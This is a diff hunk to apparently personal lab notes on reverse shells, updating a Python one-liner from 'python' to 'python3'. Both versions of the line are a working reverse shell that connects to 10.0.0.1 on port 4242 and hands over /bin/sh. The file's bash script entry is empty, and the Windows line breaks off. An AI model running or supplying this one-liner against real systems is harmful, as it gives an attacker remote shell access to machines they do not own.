@@ -13,6 +13,6 @@ A reverse shell is a shell session established on a connection that is initiated
 * For this lab I created a bash script and uploaded it to the server. The code in the script was:
   * 
 * I also used a python one-liner:
-  * `python -c 'import socket,os,pty;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.0.0.1",4242));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);pty.spawn("/bin/sh")'`
+  * `python3 -c 'import socket,os,pty;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.0.0.1",4242));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);pty.spawn("/bin/sh")'`
 * For our Windows machine we used 
 
